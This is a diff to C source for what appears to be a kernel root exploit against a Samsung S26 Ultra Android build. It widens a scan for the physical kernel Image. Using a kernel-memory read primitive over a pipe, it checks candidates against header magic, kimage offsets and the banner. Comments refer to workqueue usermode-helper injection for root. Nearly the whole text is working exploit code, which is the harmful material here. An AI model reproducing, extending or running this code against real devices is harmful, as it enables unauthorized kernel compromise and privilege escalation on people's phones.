@@ -102,6 +102,8 @@
 #define KERNEL_PHYS_REGION_BASE 0xc7000000ULL
 #define KERNEL_PHYS_REGION_END 0xcc000000ULL
 #define KERNEL_PHYS_START_GUESS 0xc7800000ULL
+#define KERNEL_IMAGE_SIZE 0x02c00000ULL
+#define KERNEL_PHYS_STEP 0x10000ULL
 #define PAGE_OFFSET 0xffffff8000000000ULL
 /*
  * workqueue UMH injection (fusion-s24u install_workqueue_umh_root, ported
@@ -3283,16 +3285,20 @@ static int verify_kernel_phys_load(int fd, unsigned char *page)
         "abogkiS948QOPS1BZK6-4k";
     if (!g_slide_set)
         return -1;
-    /* The S26 Ultra boot chain may slide physical Image placement by 64 KiB.
-     * Every candidate is read-only checked against live kimage_vaddr,
-     * kimage_voffset, the Image header and the exact kernel banner. */
-    for (int pass = 0; pass < 33; pass++)
+    /* Physical Image placement varies independently of the text slide on
+     * BZK6. Search every 64 KiB-aligned start that keeps the complete Image
+     * inside the observed RAM region. A match requires live kimage data or
+     * the exact Image header plus the exact banner. */
+    const int scan_count = (int)((KERNEL_PHYS_REGION_END -
+        KERNEL_PHYS_REGION_BASE - KERNEL_IMAGE_SIZE) / KERNEL_PHYS_STEP) + 1;
+    for (int pass = 0; pass <= scan_count; pass++)
     {
         unsigned char hdr[64];
         char banner[sizeof(banner_prefix)];
         unsigned long long candidate = pass == 0
             ? KERNEL_PHYS_START_GUESS + g_slide
-            : KERNEL_PHYS_START_GUESS + (unsigned long long)(pass - 1) * 0x10000ULL;
+            : KERNEL_PHYS_REGION_BASE +
+              (unsigned long long)(pass - 1) * KERNEL_PHYS_STEP;
         unsigned long long alias = LINEAR_MAP_BASE + candidate;
         unsigned long long image_size;
         unsigned long long image_runtime[2] = {0, 0};
@@ -3303,8 +3309,11 @@ static int verify_kernel_phys_load(int fd, unsigned char *page)
         if (pass && candidate == KERNEL_PHYS_START_GUESS + g_slide)
             continue;
         if (candidate < KERNEL_PHYS_REGION_BASE ||
-            candidate + 64 > KERNEL_PHYS_REGION_END)
+            candidate + KERNEL_IMAGE_SIZE > KERNEL_PHYS_REGION_END)
             continue;
+        if (pass && ((pass - 1) % 64) == 0)
+            logf("[+] Image scan candidate %d/%d at %#llx\n",
+                 pass, scan_count, candidate);
         if (user_pipe_read_full(
                 fd, page,
                 alias + (KIMAGE_VADDR_STATIC - KERNEL_VA_BASE),
@@ -3332,30 +3341,33 @@ static int verify_kernel_phys_load(int fd, unsigned char *page)
                  g_phys_load, image_runtime[1], wq);
             return 0;
         }
-        logf("[-] Image data candidate %#llx mismatch "
-             "vaddr=%#llx voffset=%#llx wq=%#llx selinux=%u/%u\n",
-             candidate, image_runtime[0], image_runtime[1], wq,
-             selinux_prefix[0], selinux_prefix[1]);
+        if (pass < 3 || (pass % 64) == 0)
+            logf("[-] Image data candidate %#llx mismatch "
+                 "vaddr=%#llx voffset=%#llx wq=%#llx selinux=%u/%u\n",
+                 candidate, image_runtime[0], image_runtime[1], wq,
+                 selinux_prefix[0], selinux_prefix[1]);
         if (user_pipe_read_full(fd, page, alias, hdr, sizeof(hdr)) !=
             (int)sizeof(hdr))
         {
-            logf("[-] Image candidate %#llx header read failed\n",
-                 candidate);
+            if (pass < 3 || (pass % 64) == 0)
+                logf("[-] Image candidate %#llx header read failed\n",
+                     candidate);
             continue;
         }
         image_size = u64(hdr, 16);
         if (u32(hdr, 0) != 0xfa405a4dU ||
             u32(hdr, 4) != 0x1488b819U ||
             u64(hdr, 8) != 0 ||
-            image_size != 0x02c00000ULL ||
+            image_size != KERNEL_IMAGE_SIZE ||
             u64(hdr, 24) != 0x0aULL ||
             u32(hdr, 56) != 0x644d5241U ||
             candidate + image_size > KERNEL_PHYS_REGION_END)
         {
-            logf("[-] Image candidate %#llx header mismatch "
-                 "code=%#x/%#x size=%#llx flags=%#llx magic=%#x\n",
-                 candidate, u32(hdr, 0), u32(hdr, 4),
-                 image_size, u64(hdr, 24), u32(hdr, 56));
+            if (pass < 3 || (pass % 64) == 0)
+                logf("[-] Image candidate %#llx header mismatch "
+                     "code=%#x/%#x size=%#llx flags=%#llx magic=%#x\n",
+                     candidate, u32(hdr, 0), u32(hdr, 4),
+                     image_size, u64(hdr, 24), u32(hdr, 56));
             continue;
         }
         memset(banner, 0, sizeof(banner));
@@ -3376,7 +3388,9 @@ static int verify_kernel_phys_load(int fd, unsigned char *page)
              g_phys_load, image_size);
         return 0;
     }
-    logf("[-] no verified physical Image at fixed/slide candidates\n");
+    logf("[-] no verified physical Image in %#llx-%#llx scan\n",
+         KERNEL_PHYS_REGION_BASE,
+         KERNEL_PHYS_REGION_END - KERNEL_IMAGE_SIZE);
     return -1;
 }
 
